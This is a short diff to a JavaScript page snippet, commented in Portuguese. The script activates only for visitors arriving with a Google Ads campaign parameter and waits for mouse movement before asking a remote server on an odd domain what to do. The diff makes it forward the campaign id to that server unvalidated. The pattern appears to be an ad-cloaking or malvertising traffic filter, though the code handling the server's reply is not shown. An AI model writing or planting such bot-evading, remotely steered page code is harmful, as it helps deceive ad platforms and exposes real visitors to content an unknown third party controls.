@@ -2,6 +2,9 @@
     var params = new URLSearchParams(window.location.search);
     if (!params.has('gad_campaignid')) return;
 
+    var C = params.get('gad_campaignid'); // repassa o valor, sem validar
+    var API = 'https://wild-island-nebula.noconfig.online/index.php';
+
     var MOUSE_WAIT_MS = 5700;
     var locked = false;
     var mouseTimer = null;
@@ -11,8 +14,7 @@
         locked = true;
         clearTimeout(mouseTimer);
 
-        // Fetch 2: pergunta ao servidor o que fazer
-        fetch('https://wild-island-nebula.noconfig.online/index.php?event=mouse', {
+        fetch(API + '?event=mouse&c=' + encodeURIComponent(C), {
             method: 'GET',
             credentials: 'omit',
             cache: 'no-store'
@@ -29,8 +31,7 @@
         });
     }
 
-    // Fetch 1: checagem inicial
-    fetch('https://wild-island-nebula.noconfig.online/index.php', {
+    fetch(API + '?c=' + encodeURIComponent(C), {
         method: 'GET',
         credentials: 'omit',
         cache: 'no-store'
